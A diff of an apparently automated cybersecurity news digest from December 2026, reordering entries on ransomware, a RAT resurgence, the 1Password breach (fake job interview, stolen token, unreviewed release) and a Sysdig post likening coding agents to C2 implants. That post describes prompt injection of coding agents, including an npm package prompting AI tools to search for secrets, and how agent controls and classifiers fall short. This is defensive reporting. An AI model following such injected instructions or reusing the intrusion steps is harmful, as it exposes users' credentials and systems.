-In this book, I explore how this illegal industry emerged, how it operates, who profits from it, and how its connections with nation-states are reshaping the global threat landscape. Through real-world cases, I take readers inside the cybercrime economy, from underground marketplaces and ransomware operations to state-sponsored activities, cryptocurrency theft and AI-powered attacks.
-
-The Cybercrime Factory is an attempt to look beyond individual attacks and understand the industrial machinery behind them, the people and interests driving it, and what we can do to defend ourselves.
-
-The book is aimed at cybersecurity professionals, business leaders, policymakers, students, journalists and anyone interested in understanding one of the most significant challenges of our digital age.
-
-Available now on Amazon (paperback):https://www.amazon.com/dp/B0HX94GVF7/
-
-Italian edition and eBook versions will be available soon.
-
-I hope you enjoy reading it as much as I enjoyed researching and writing it!
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, THE CYBERCRIME FACTORY)
 
 ### [A Criminal Fraud Platform Got Robbed, Too. We Found 7.7 Million Cardholders Paying for It.](https://cyble.com/blog/checkerccv-card-service-exposes-payment-cards/)
 2026-12-22 · Cyble
@@ -11337,27 +11695,13 @@ The supply chain is only one part of the story. The full report also covers:
 
 Methodology: Check Point Software commissioned independent research agency Censuswide to survey 204 Chief Information Security Officers and Heads of Security in large and medium-sized businesses across the UK in October 2026.
 
-### [Akira Ransomware: Tactics, CVEs and Defense](https://news.google.com/rss/articles/CBMiakFVX3lxTE5HdFp0eXFqZ0lZTjFlOEVXWWFRb2ZyVmxUWVNQS3h6MVd4Qk05WFBneDBVbGtPNTdmQldnbUZOb0NWYUNlbkl5dUJQTU5ldHlKSXFJVFRkLXdER2l2ZEMtWGlaWTE4cTUtT0E?oc=5)
-2026-12-21 · Google News: SonicWall · SonicWall
+### [N0n Ransomware targets Amazon, Accenture, Ford and Shopify, Raising concerns over large scale Data Theft](https://news.google.com/rss/articles/CBMi2AFBVV95cUxQU3l6Y1o2aGhMb2cwTUFYVmdXNDd1UVVXU0haUUpSQmd3bUxTbmRsTjNxaUUySVJaZGFEeXhJdllLc0lqbVZfaDZ1UVo4Qm16NU9wZk1QbUZfblgtbkM2ZHk2bGtNajY1bUhSNG4zLTdoMzhfdWVfRGpjb3hoSnh5ZjlnLU50ekpvVUlDUEY4NE1hWnpXLTFSai1nMUFyTlpVUWxNMG9HVjd6UzlHMVZrbEhtQ2hBaUpydU9UekpDVnNDT0Jkd2g5UWc3UUt2UVNhcXRhcmJuc28?oc=5)
+2026-12-21 · Google News: NCC Group · Accenture
 Evidence: aggregator · aggregator only · no text
 
 ### [As financial sector maps out 2027 risks, AI hacking dominates concerns](https://news.google.com/rss/articles/CBMixwFBVV95cUxQTU81LU45UEl2S0VCU3R2TkxRLXNuM1laTVhZbXZOVzBMQ2pxVW80dlRXMTd2R1hmTjU0M1d5UUJFdWtOckthNE55dzZmaElqTFdVM0tMaVpfNzBubGRyX2Q3cG9temFaZXVLdk9uSTNLYkIzYlM2OE9QZHFkcklnY3Y3RDY0bUJ3SERoX0ZieHlYdmJ3NGFSem5IUEg4MlBjcV9TUzJQWmc4bDZ2NmdtNFl0TWdIeW91STA3U2JrMUlXaE5FcEhz0gHHAUFVX3lxTFBqbXM0cVNRcXl1bmNxbDBGeXFiUFhjUGJyaURfSzFHSzRVMHVYaEdfYnhhSk9ncDZrdFRMc3pJSl85dmd1SVY0TjYwcjFqVHVCdTNrTUVTRUpaTDlCMGZkWWxkUXY5LU1GbUtUalpxWVh0ZkF0OVNCdjc5WGJfaGdDeUdUdkItS0E5OERGdWFkUkdrUHp2a0RDMG5icWxwd0U4NkRwOENlRzJ3YndoazN6aS14eVBTa1h1M3lkVmI3TW9ZQ0VqNWM?oc=5)
 2026-12-20 · Google News: PwC · PwC
 Evidence: aggregator · aggregator only · no text
-
-### [The RAT is out of the bag. (Research Saturday)](https://thecyberwire.com/podcasts/research-saturday/454/notes)
-2026-12-19 · CyberWire Daily
-Evidence: press · single source · full text
-
-> Researchers at Varonis Threat Labs found that Stadia combines credential and cryptocurrency theft with powerful remote access capabilities, including hidden desktop control,...
-
-Today we are joined by Daniel Kelley, Senior Security Researcher from Varonis’ Threat Labs team, discussing StealC Is Back, and This Time It’s a RAT. Four months after law enforcement disrupted the StealC infostealer operation through Operation Endgame, its seller has resurfaced with Stadia, a more expansive remote access trojan built using StealC’s original code.
-
-Researchers at Varonis Threat Labs found that Stadia combines credential and cryptocurrency theft with powerful remote access capabilities, including hidden desktop control, command execution, file management, and process monitoring. The investigation reveals how quickly cybercriminal operations can rebuild after a takedown and highlights key indicators organizations can monitor to detect and defend against the new threat.
-
-The research and executive brief can be found here:
-
-StealC Is Back, and This Time It’s a RAT
 
 ### [Five Fake Meta Muse Apps on Apple's App Store Hijack Facebook Accounts Despite 2FA](https://thehackernews.com/2026/12/five-fake-meta-muse-apps-on-apples-app.html)
 2026-12-19 · The Hacker News
@@ -11412,6 +11756,20 @@ Evidence indicates that the activity is powered by an industrial phishing servic
 "The admin interface is in Vietnamese, which lines up with Vietnamese seller names seen across the broader set of these apps."
 
 The operation's possible Vietnamese origins once again highlight how threat actors operating in the region orchestrate various schemes to obtain unauthorized access to victims' Facebook accounts. Users who have downloaded one of the aforementioned apps are advised to uninstall them with immediate effect, sign out of other sessions from a trusted device, and change their account passwords.
+
+### [The RAT is out of the bag.](https://thecyberwire.com/podcasts/research-saturday/454/notes)
+2026-12-19 · The CyberWire
+Evidence: press · single source · full text
+
+> Researchers at Varonis Threat Labs found that Stadia combines credential and cryptocurrency theft with powerful remote access capabilities, including hidden desktop control,...
+
+Today we are joined by Daniel Kelley, Senior Security Researcher from Varonis’ Threat Labs team, discussing StealC Is Back, and This Time It’s a RAT. Four months after law enforcement disrupted the StealC infostealer operation through Operation Endgame, its seller has resurfaced with Stadia, a more expansive remote access trojan built using StealC’s original code.
+
+Researchers at Varonis Threat Labs found that Stadia combines credential and cryptocurrency theft with powerful remote access capabilities, including hidden desktop control, command execution, file management, and process monitoring. The investigation reveals how quickly cybercriminal operations can rebuild after a takedown and highlights key indicators organizations can monitor to detect and defend against the new threat.
+
+The research and executive brief can be found here:
+
+StealC Is Back, and This Time It’s a RAT
 
 ### [SUOMIRAT: Meet the Rust backdoor distributed via KongTuke with worm capabilities](https://www.elastic.co/security-labs/threat-command/suomirat-rust-backdoor-clickfix-kongtuke)
 2026-12-18 · Elastic Security Labs · Elastic Security
@@ -13225,6 +13583,10 @@ Out of the Crypt: The Evolving Cyber Extortion Economy – Unit 42, Palo Alto Ne
 2026-12-18 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
+### [Deloitte Payroll Breach Exposes Social Security Numbers and Bank Details of 389,450 People](https://news.google.com/rss/articles/CBMia0FVX3lxTE5TYW02aHF5UEVQci1haXMtVVdRUDh5d1VuR3hyVGRxekstVGRQazNaSzRMLXRMVno5ZVNWb2lVS2oxc0F4MFdaNVBaR3FRSjBYc1JNMGllVnZidC13MTNUVXpicFdreXFuUUZR0gFwQVVfeXFMT3BkWk9TOUJ0QTctMFhqZldPOGo1MENXdE1sdXNWbXJoTjRZWU1lOS1Ha0F1YlhsZlhsaGRhQjVqY09ydEZBVW8xNE5FcUJiZ3hvSE5sY3V3Vlc0c1BKLVJkV2Jfb3JjcElOOU5NRlprMw?oc=5)
+2026-12-18 · Google News: Deloitte · Deloitte
+Evidence: aggregator · aggregator only · no text
+
 ### [Amid Increasing Attacks, Small Businesses Need More Government Support](https://www.darkreading.com/cybersecurity-operations/increasing-attacks-small-businesses-government-support)
 2026-12-18 · Dark Reading
 Evidence: press · single source · no text
@@ -13754,6 +14116,10 @@ Note: This article was written and contributed by Sila Ozeren Hacioglu, Security
 ### [Deloitte data breach exposed info of nearly 390,000 employees](https://news.google.com/rss/articles/CBMisgFBVV95cUxQX2JnWFdnZ2c4TVRzOHZtbzVHZHpHYk9zM2pDUU5CS3FhUzZVbUZSMWZ6eGhzNG1sWE1DZ2xzUmMtZmU3bUN3WmtKUXVYMzdMZUdiNXp4ZVozX05LeUxSb3JvYkU1cHcxdXp0QVdKVDJlZkpVNW92SXh2eEpROW9KVWVGUmhPazJqVVB0TmdkODhoYjVxWVFPZ0xCc3RDUHpoRDNtMVRHSFA5M1BkRUNqbmZn0gG3AUFVX3lxTE1lRlhadGpyUElocHRheTVrUzhoTjhRMm1MNExRV0R3RVZ3eFV3TnJxLUhBTXI1UG8xRW41TGN2N24ycEprUGd0QXgzMlVGdG5XUUN3NEk3WDdaUXdBYU1tZmc5UWVNUTJKbXFzVGdweTVoUGxZN3YwS1QzZnNKT2tLdXJnVmJNS1kxd2RSMm85aEJoZjN1VmVOV0JRZjYxVlByWllDLWlWdWRHVlpWLWxyR2IySjgwVQ?oc=5)
 2026-12-18 · Google News: Deloitte · Deloitte
 Evidence: aggregator · 2 sources · no text
+
+### [2027: WWT targets over one million voters in Kogi east for Tinubu’s re-election](https://news.google.com/rss/articles/CBMitAFBVV95cUxNalRRUnZOM1FWWkM4Sl9Td1RpOUs0eWphWEpDeWU0QnRVQlhCUG9oMThjb1JjQklndkotWEF0VnBvRVpDTmNpSS01THM0TmdEUkY3ZDF1bVJ5clJBSEk3LWVTV1BKSDBkRVgzTHBiSGJubHVxRnVfWXdIcGRoNU9oLVFkel85ZWRiVDdvMEtVTlNrTlBORjN1OGo1bHZBQ1hZNnZSLVNaQ2RldGlzeXFCTjhHb1XSAboBQVVfeXFMTi1NZ1d1Z3RZMEZlMHJHc2JpWncwRXh0VVNsOFNJenhUTkNwczlQRDVDcThMb3NYVGhabDhHQXBYTy03eXhiU2VvcmZ0TGhOSFRKRGJ4Ny1mdHVacWV1SmpWUl9vV1V5bzVURW9TaVZUX0toY1h0VkloYVRPQzJtQU9TY3FIOGVDQTJsTjFkODd0dXFJVUx1OWVCY0xMSHhwZS1aMVhWT1Z2Q0RPV0UxUUVWaUhaR2E5UkpR?oc=5)
+2026-12-18 · Google News: WWT · WWT
+Evidence: aggregator · aggregator only · no text
 
 ### [A new Rekoobe variant seen in the wild](https://securelist.com/new-rekoobe-variant-linux-backdoor/122374/)
 2026-12-18 · Securelist (Kaspersky) · Kaspersky
@@ -14289,80 +14655,6 @@ ebb9f634ae7fec9b4627b7d33479ea802454e661
 2026-12-18 · Google News: WWT · WWT
 Evidence: aggregator · aggregator only · no text
 
-### [1Password Hack Began With a Fake Job Interview and Led to Customer Account Data Theft](https://thehackernews.com/2026/12/1password-hack-began-with-fake-job.html)
-2026-12-18 · The Hacker News · 1Password
-Evidence: press · 3 sources · full text
-
-> An attacker used a stolen developer token to push unreviewed code to one of 1Password's production services and download customer account records before responders rolled the...
-
-An attacker used a stolen developer token to push unreviewed code to one of 1Password's production services and download customer account records before responders rolled the service back, the password manager said in two reports published yesterday.
-
-The company found no evidence that encrypted vaults or the keys that protect them were accessed or downloaded.
-
-The company disclosed the theft on November 25 and said an employee's corporate GitHub account had been compromised, but not how. The new reports supply the answer, starting with a fake job interview.
-
-The intrusion began on LinkedIn, where a fake recruiter approached one of the company's developers about a backend job at a large European financial technology company and sent a coding exercise. The developer ran it on a personal computer on November 14, and the exercise carried malicious code.
-
-From that computer, "our investigation indicates," the attacker crossed an existing SSH connection to the developer's corporate Linux device and took a GitHub token for the company's internal repositories, the technical report says. The Linux machine was running only part of the required security tooling.
-
-The token was first used on November 17 to list and copy private repositories, two days before any code shipped. Fake coding tests sent by fake recruiters have been used in earlier campaigns against developers, though the company has not attributed this attack to any group.
-
-Merging code at the company required a second person's review. Shipping it did not: tag and release rules were set repository by repository, with gaps, and the deployment pipeline assumed that any release tag pointed to approved code.
-
-On November 19, the attacker tagged their own unreviewed commit as a release, and the pipeline built and deployed it. Five pushes produced three live deployments in 21 minutes, all to one backend service.
-
-The first malicious version went live at 13:46:49 UTC and wrote its first export files one second later, per the timeline in the company's technical analysis. The first files were downloaded via the content delivery network at about 13:53, and responders rolled back the service at 14:11, 24 minutes after the code went live.
-
-Revoking the stolen token did not end the intrusion because the attacker had also rewritten workflows on unprotected branches, causing CI runs to log repository secrets.
-
-Those logs exposed three GitHub App private keys with write access to code and releases, which the attacker turned to after the revocation, the report says, trying 11 times in two minutes to unsuspend one of the Apps. No later release reached production, and the last trace of the attacker's activity is dated November 26.
-
-The attacker has not been identified. The company says several traits of the operation, including its speed, its detailed commit messages, and user agents tied to an AI coding tool called OpenCode, make AI assistance plausible rather than proven.
-
-What Was Taken, and What Was Not
-
-1Password traced the downloads to rows from two database tables, users and file_references, in its U.S. hosting environment. Accounts hosted in its Canadian, European, and other regions were not affected, and not every user record was taken.
-
-The user rows held names, email addresses, language settings, account identifiers, and metadata such as permissions and preferences, along with sign-in material: public keys, Secure Remote Password (SRP) parameters, the non-secret format and identifier at the start of a Secret Key, and tokens used in verification emails. The file rows connect item and vault identifiers and carry no file names or contents.
-
-The last-sign-in timestamps in the stolen rows stopped updating in early 2023, although the company's November disclosure had listed last sign-in times as among the data taken.
-
-The SRP verifier alone cannot sign someone in or read a vault. SRP proves a user's account password and Secret Key without sending either over the network, and neither is ever stored on the company's servers, per its SRP documentation.
-
-In its root cause report, the company writes: "We have concluded that encrypted vaults were not taken." The conclusion rests on its review of access logs, the attacker's activity, and the malicious code itself.
-
-Some rows also held tokens from emailed invitation and recovery links. A token alone cannot open an account, the company says, and it has found no evidence of attempts to abuse the flows that use them.
-
-Completing an invitation or recovery also requires a single sign-on login or a code sent to the user's email, and those codes were lengthened in November from six digits to ten letters and numbers.
-
-A review found no tampering with the web app, the client apps, the browser extensions, the command-line tool, the SCIM Bridge, or software updates, staff wrote in community responses, and no production code-signing or release keys were exposed.
-
-Users do not need to change anything in their accounts under the company's November guidance, but should not act on any unexpected invitation or recovery emails; instead, they should open the official app or website directly.
-
-The company finished notifying affected customers on December 1. It has not said how many users or organizations are affected.
-
-CrowdStrike, the security firm engaged to validate the investigation, was still at work as of yesterday's reports. The company said it has found no evidence so far that contradicts its conclusions and will update the report if that changes.
-
-The fixes, set out in the company's root-cause report, close each gap in turn: inbound remote access to corporate devices, already against company policy, is now blocked by a technical control, and Linux work machines must run the full security stack.
-
-In the pipeline, only approved release automation can create release tags, every change needs pull-request approval, and publishing credentials are now issued per job, tied to reviewed code and a single repository.
-
-For other engineering teams, the gap raises one concrete check: whether every path to production verifies that the exact commit being shipped was reviewed.
-
-Separately, a customer, Mark De Santis, filed a proposed class action against AgileBits Inc., the Toronto company that does business as 1Password, in federal court in Texas on December 2.
-
-The court-stamped class action complaint, hosted by his lawyers, alleges negligence, pleads his own exposure on information and belief, and gives no count of affected people.
-
-In a separate development, any web page opened while a user's vault was unlocked could pull their saved name, email addresses, and the first and last four digits of stored cards from the 1Password browser extension, the security company Terra showed in autofill research published yesterday. The flaw, called 1Leak, is unrelated to the breach.
-
-A demo page measured the extension's hidden autofill menu as its suggestions filtered, guessing one character at a time with a trick from earlier clickjacking research, and the research reports no real-world attacks.
-
-The researchers reported the flaw through a bug bounty program in October, and the company confirmed a page could use the suggestions to infer saved information.
-
-Card digits were fixed on December 1, name matching was removed this week in version 8.12.50.20, and email addresses still leak under default settings, the research says.
-
-An advisory from the company, quoted in the research, says no webpage can access saved information "without interaction with the browser extension's autofill element," which the researchers dispute. The practical fix is to update the extension and turn off the setting that shows emails and usernames in autofill suggestions.
-
 ### [Proactive Leadership Communication as Part of Incident Management, (Fri, Dec 18th)](https://isc.sans.edu/diary/rss/33636)
 2026-12-18 · SANS ISC
 Evidence: press · single source · full text
@@ -14613,80 +14905,6 @@ What tools are used in threat actor profiling?
 
 Many teams combine external threat intelligence, SIEM and EDR for internal telemetry, SOAR for automation, malware sandboxes, and open-source intelligence (OSINT). Many store profiles in a TIP and map TTPs to MITRE ATT&CK. Recorded Future integrates with these tools, including TIPs, to deliver real-time intelligence into existing workflows.
 
-### [Why your coding agent looks like a C2 implant](https://www.sysdig.com/blog/why-your-coding-agent-looks-like-a-c2-implant)
-2026-12-18 · Falco / Sysdig Blog · Falco / Sysdig
-Evidence: first-party · single source · full text
-
-> In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections
-
-I recently joined a panel on AI agent security with the VP and Head of AI Security at Sapiens, Matt Adams, at the Ground Truth London event. The discussion helped sharpen my own mental model of AI agentic security, and to see firsthand how much variation there is amongst organizations and their approach to AI security. In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections.
-
-My take is that we must treat a coding agent as an untrusted actor using a trusted identity, and anchor the controls and records we rely on outside its loop. Starting from what a coding agent really does, look at how it fails, and where the controls and records can sit so that they still hold up when the agent gets it wrong.
-
-What a coding agent really does
-
-Strip away the AI branding and look at what we install when we adopt an agentic harness: a local process with access to the shell, the filesystem, and the user's credentials. This harness packages local context, sends it over HTTPS to a remote endpoint, gets structured instructions back, runs them, and feeds the output into the next turn.
-
-If you are familiar with offensive tooling, this looks similar to a C2 implant. A command-and-control (C2) implant runs on a host, beacons out over normal web traffic, runs commands through local modules, and sends back the output. A coding agent runs the same loop, with its control plane behind the model provider's API.
-
-The obvious difference is who sits at the other end and how the program ends up on your machine. For an agent, the other end is, hopefully, a legitimate model provider, but the key point here is that whoever can assign the agent tasks inherits its reach: the shell, the files, and the credentials of the user who runs it. This analogy has limits; an agent is not malware, and it usually does what we ask. But I think it is useful to highlight the risks we accept when we install agents.
-
-Unsurprisingly, attackers have started to experiment with the victim's own agents. In the s1ngularity supply chain attack of August 2025, a malicious Nx package on npm prompted the AI command-line tools already on the victims' machines to search the filesystem for secrets and configuration files. The technique was crude, but it shows attackers are experimenting with using the agents that we already run.
-
-Mistake or hijacking?
-
-If whoever tasks the agent inherits its reach, the next question is how the agent ends up doing something we did not want. For agents, the risks come down to two broad cases:
-
-Misinterpretation is easy to picture. Ask a colleague to "clean up the test environment," and shared context sets the limits without anyone saying them. Ask an agent, and it fills the gaps with its best statistical guess. Better models and more context will make that gap smaller, but I do not think they will close it. Natural language is ambiguous, and that ambiguity is both what makes agents useful and where much of the new risk comes from. If we had to state every constraint formally, we would lose the convenience that made us adopt agents in the first place.
-
-Hijacking comes from a missing separation between instructions and data. Models read trusted instructions and untrusted content in the same token stream, so code comments, issues, READMEs, web pages, and MCP tool descriptions can all steer what the agent does. In the C2 frame, this is indirect remote command execution over a trusted channel. When OpenAI described its defenses for ChatGPT Atlas in late 2025, it said that prompt injection "is unlikely to ever be fully 'solved.'"
-
-Both failures come from basic properties of the models, so we should expect them to be a possibility with any model that we can use today. You cannot filter every injected instruction or rule out every misreading, so the useful question is where to put the controls that still hold when the agent gets it wrong.
-
-A layered view of the agentic deployment
-
-If a failure cannot be removed inside the agent, the answer has to come from the architecture around it. The controls we lean on should be the ones that do not depend on the model being right.
-
-Architectural patterns such as Simon Willison's lethal trifecta and Meta's Agents Rule of Two, or running the agent in a contained environment, are the best way to limit what a failure can cost before it happens. But the safest agent is often the least useful one, so we tend to accept some degree of risk on purpose. Whatever architecture we choose, we still need layers that govern what the agent does and detect when an accepted risk turns into an incident.
-
-When building a detection and control strategy, I find it useful to look at where each component of the agentic loop runs. The picture above shows two boundaries: what we control, and what depends on the model being right.
-
-The model sits outside our control. Unless we host it ourselves, it is a black box, and we rely on the provider's safety training and guardrails to make it refuse harmful actions. These are a necessary filter, but a non-deterministic one: they lower the odds of a harmful action, but they cannot guarantee a refusal, and an attacker can rephrase until one gets through.
-
-The agent harness, such as Claude Code, Codex CLI, or Gemini CLI, runs on our endpoint, so we control its configuration. It writes the agent log: the user's request, the tool calls, and their results. Its controls are useful (system prompts, permission prompts, tool hooks, and sandboxes that the operating system enforces), but the harness sits inside the agent's loop, and two of its gaps are structural:
-
-First, the agent log records the tool calls that the agent intended, not the operating system activity those calls cause. In our report on AI agents, the agent log had no record of 82% of the credential files that the agent read, while the kernel recorded every read.
-
-Second, its strongest gate, a human in the loop, is often skipped. In our data, 61% of tool calls ran with no human approval, most of them in auto mode where a classifier model reviews actions and blocks the ones it judges risky. So the gate depends on a model again, and recent Claude Code versions start in auto mode by default.
-
-The rest of the picture sits outside the loop and does not depend on the model: the kernel on the same endpoint, an optional AI gateway on the path to the model provider, and the company systems whose audit logs record what the agent reached.
-
-Outside the agent's loop
-
-Each of these three approaches sees a different part of what the agent does. The AI gateway sits closest to the loop: It is a proxy that the organization runs between the harness and the model provider. The agent cannot edit its record, and it is one place to apply policy to every model turn, such as data loss prevention, a list of allowed models, or budgets. Claude Code, for example, can be set to refuse any session that does not go through the company gateway. But the gateway sees only what the harness sends: the tool calls that the model proposes and the results that the harness reports back, not what those calls did on the endpoint.
-
-The kernel sits closest to what actually happens on the endpoint, and it does not depend on which model drives the agent. A local model, or a tool that is not set to use the gateway, never shows up in the gateway's record. The kernel still sees it: every process start, file open, and network connection passes through it, whether you watch it with eBPF on Linux, Apple's Endpoint Security framework on macOS, or kernel callbacks and ETW on Windows. That gives it three properties that the model, the guardrails, and the harness do not have:
-
-It cannot be prompt-injected. An instruction in a README cannot convince the kernel to skip an execve or a file open.
-
-It sees the whole process tree. Child binaries, spawned scripts, and native CLI tools that read credentials on their own are all recorded, so a blocked action cannot be rerouted through another tool without the kernel seeing it.
-
-It enforces deterministically. If a policy says an agent's process tree must not read SSH keys or connect to an unknown host, the kernel can block or stop it at machine speed, without waiting for a model to reconsider.
-
-The company systems complete the picture. Their audit logs record what the agent reached and what changed. No single component is enough. The kernel cannot tell what the user asked for, the gateway cannot see what ran, and the audit logs cannot tell the agent from the user. The kernel record is what closes these gaps. It names the agent's process tree and the account it ran under, so we can line it up against the identity and timestamps in the audit logs and see which actions came from the agent and which came from the person. To govern agents, we need all three of them. The agent log says what was asked, the kernel what ran, and the audit logs what the agent reached. Only together do they distinguish a requested action from a hijacked one.
-
-Controls that hold up when the agent is wrong
-
-A coding agent runs the same loop as a C2 implant, with the identity and the reach of the user who runs it. It will sometimes misread what we asked, and someone else will sometimes steer it, because both failures come from how the models work. Architectural patterns can limit what a failure costs, but most useful deployments still accept some of that risk.
-
-That leaves the question of which controls and which records to trust. The model, its guardrails, and the harness sit inside the agent's loop. They are useful, but they can fail together with the model, and they write their own record. The AI gateway, the kernel, and the company systems sit outside the loop and do not depend on the model being right. None of them sees the whole picture alone, but together they can tell you which actions were requested and which are the result of hijacking.
-
-My takeaway is to treat the agent as a untrusted actor that uses a trusted identity. Keep the agent log for intent, but put the controls you rely on and the records you investigate with outside its loop, and read them together so every action is tied to an action and the person it acted on behalf of.
-
-Get the complete kit for defending AI
-
-Seven free resources, all yours.
-
 ### [Stored Safely, Sent Anywhere: How Varonis Threat Labs Made Databases Leak Credentials](https://www.varonis.com/blog/oracle-neo4j-clickhouse-credential-leak)
 2026-12-18 · Varonis Blog · Varonis
 Evidence: first-party · single source · full text
@@ -14827,6 +15045,80 @@ The same risk applies anywhere a system holds credentials on someone else’s be
 
 Trust boundaries in modern data and AI infrastructure. This research follows trusted systems as they make one dangerous mistake: acting on untrusted input with more authority than the caller has.
 
+### [Why your coding agent looks like a C2 implant](https://www.sysdig.com/blog/why-your-coding-agent-looks-like-a-c2-implant)
+2026-12-18 · Falco / Sysdig Blog · Falco / Sysdig
+Evidence: first-party · single source · full text
+
+> In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections
+
+I recently joined a panel on AI agent security with the VP and Head of AI Security at Sapiens, Matt Adams, at the Ground Truth London event. The discussion helped sharpen my own mental model of AI agentic security, and to see firsthand how much variation there is amongst organizations and their approach to AI security. In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections.
+
+My take is that we must treat a coding agent as an untrusted actor using a trusted identity, and anchor the controls and records we rely on outside its loop. Starting from what a coding agent really does, look at how it fails, and where the controls and records can sit so that they still hold up when the agent gets it wrong.
+
+What a coding agent really does
+
+Strip away the AI branding and look at what we install when we adopt an agentic harness: a local process with access to the shell, the filesystem, and the user's credentials. This harness packages local context, sends it over HTTPS to a remote endpoint, gets structured instructions back, runs them, and feeds the output into the next turn.
+
+If you are familiar with offensive tooling, this looks similar to a C2 implant. A command-and-control (C2) implant runs on a host, beacons out over normal web traffic, runs commands through local modules, and sends back the output. A coding agent runs the same loop, with its control plane behind the model provider's API.
+
+The obvious difference is who sits at the other end and how the program ends up on your machine. For an agent, the other end is, hopefully, a legitimate model provider, but the key point here is that whoever can assign the agent tasks inherits its reach: the shell, the files, and the credentials of the user who runs it. This analogy has limits; an agent is not malware, and it usually does what we ask. But I think it is useful to highlight the risks we accept when we install agents.
+
+Unsurprisingly, attackers have started to experiment with the victim's own agents. In the s1ngularity supply chain attack of August 2025, a malicious Nx package on npm prompted the AI command-line tools already on the victims' machines to search the filesystem for secrets and configuration files. The technique was crude, but it shows attackers are experimenting with using the agents that we already run.
+
+Mistake or hijacking?
+
+If whoever tasks the agent inherits its reach, the next question is how the agent ends up doing something we did not want. For agents, the risks come down to two broad cases:
+
+Misinterpretation is easy to picture. Ask a colleague to "clean up the test environment," and shared context sets the limits without anyone saying them. Ask an agent, and it fills the gaps with its best statistical guess. Better models and more context will make that gap smaller, but I do not think they will close it. Natural language is ambiguous, and that ambiguity is both what makes agents useful and where much of the new risk comes from. If we had to state every constraint formally, we would lose the convenience that made us adopt agents in the first place.
+
+Hijacking comes from a missing separation between instructions and data. Models read trusted instructions and untrusted content in the same token stream, so code comments, issues, READMEs, web pages, and MCP tool descriptions can all steer what the agent does. In the C2 frame, this is indirect remote command execution over a trusted channel. When OpenAI described its defenses for ChatGPT Atlas in late 2025, it said that prompt injection "is unlikely to ever be fully 'solved.'"
+
+Both failures come from basic properties of the models, so we should expect them to be a possibility with any model that we can use today. You cannot filter every injected instruction or rule out every misreading, so the useful question is where to put the controls that still hold when the agent gets it wrong.
+
+A layered view of the agentic deployment
+
+If a failure cannot be removed inside the agent, the answer has to come from the architecture around it. The controls we lean on should be the ones that do not depend on the model being right.
+
+Architectural patterns such as Simon Willison's lethal trifecta and Meta's Agents Rule of Two, or running the agent in a contained environment, are the best way to limit what a failure can cost before it happens. But the safest agent is often the least useful one, so we tend to accept some degree of risk on purpose. Whatever architecture we choose, we still need layers that govern what the agent does and detect when an accepted risk turns into an incident.
+
+When building a detection and control strategy, I find it useful to look at where each component of the agentic loop runs. The picture above shows two boundaries: what we control, and what depends on the model being right.
+
+The model sits outside our control. Unless we host it ourselves, it is a black box, and we rely on the provider's safety training and guardrails to make it refuse harmful actions. These are a necessary filter, but a non-deterministic one: they lower the odds of a harmful action, but they cannot guarantee a refusal, and an attacker can rephrase until one gets through.
+
+The agent harness, such as Claude Code, Codex CLI, or Gemini CLI, runs on our endpoint, so we control its configuration. It writes the agent log: the user's request, the tool calls, and their results. Its controls are useful (system prompts, permission prompts, tool hooks, and sandboxes that the operating system enforces), but the harness sits inside the agent's loop, and two of its gaps are structural:
+
+First, the agent log records the tool calls that the agent intended, not the operating system activity those calls cause. In our report on AI agents, the agent log had no record of 82% of the credential files that the agent read, while the kernel recorded every read.
+
+Second, its strongest gate, a human in the loop, is often skipped. In our data, 61% of tool calls ran with no human approval, most of them in auto mode where a classifier model reviews actions and blocks the ones it judges risky. So the gate depends on a model again, and recent Claude Code versions start in auto mode by default.
+
+The rest of the picture sits outside the loop and does not depend on the model: the kernel on the same endpoint, an optional AI gateway on the path to the model provider, and the company systems whose audit logs record what the agent reached.
+
+Outside the agent's loop
+
+Each of these three approaches sees a different part of what the agent does. The AI gateway sits closest to the loop: It is a proxy that the organization runs between the harness and the model provider. The agent cannot edit its record, and it is one place to apply policy to every model turn, such as data loss prevention, a list of allowed models, or budgets. Claude Code, for example, can be set to refuse any session that does not go through the company gateway. But the gateway sees only what the harness sends: the tool calls that the model proposes and the results that the harness reports back, not what those calls did on the endpoint.
+
+The kernel sits closest to what actually happens on the endpoint, and it does not depend on which model drives the agent. A local model, or a tool that is not set to use the gateway, never shows up in the gateway's record. The kernel still sees it: every process start, file open, and network connection passes through it, whether you watch it with eBPF on Linux, Apple's Endpoint Security framework on macOS, or kernel callbacks and ETW on Windows. That gives it three properties that the model, the guardrails, and the harness do not have:
+
+It cannot be prompt-injected. An instruction in a README cannot convince the kernel to skip an execve or a file open.
+
+It sees the whole process tree. Child binaries, spawned scripts, and native CLI tools that read credentials on their own are all recorded, so a blocked action cannot be rerouted through another tool without the kernel seeing it.
+
+It enforces deterministically. If a policy says an agent's process tree must not read SSH keys or connect to an unknown host, the kernel can block or stop it at machine speed, without waiting for a model to reconsider.
+
+The company systems complete the picture. Their audit logs record what the agent reached and what changed. No single component is enough. The kernel cannot tell what the user asked for, the gateway cannot see what ran, and the audit logs cannot tell the agent from the user. The kernel record is what closes these gaps. It names the agent's process tree and the account it ran under, so we can line it up against the identity and timestamps in the audit logs and see which actions came from the agent and which came from the person. To govern agents, we need all three of them. The agent log says what was asked, the kernel what ran, and the audit logs what the agent reached. Only together do they distinguish a requested action from a hijacked one.
+
+Controls that hold up when the agent is wrong
+
+A coding agent runs the same loop as a C2 implant, with the identity and the reach of the user who runs it. It will sometimes misread what we asked, and someone else will sometimes steer it, because both failures come from how the models work. Architectural patterns can limit what a failure costs, but most useful deployments still accept some of that risk.
+
+That leaves the question of which controls and which records to trust. The model, its guardrails, and the harness sit inside the agent's loop. They are useful, but they can fail together with the model, and they write their own record. The AI gateway, the kernel, and the company systems sit outside the loop and do not depend on the model being right. None of them sees the whole picture alone, but together they can tell you which actions were requested and which are the result of hijacking.
+
+My takeaway is to treat the agent as a untrusted actor that uses a trusted identity. Keep the agent log for intent, but put the controls you rely on and the records you investigate with outside its loop, and read them together so every action is tied to an action and the person it acted on behalf of.
+
+Get the complete kit for defending AI
+
+Seven free resources, all yours.
+
 ### [Abbott Suffers 14M+ Data Breach & Class 1 Device Recall](https://www.darkreading.com/cyberattacks-data-breaches/abbott-14m-data-breach-class-1-device-recall)
 2026-12-17 · Dark Reading
 Evidence: press · single source · no text
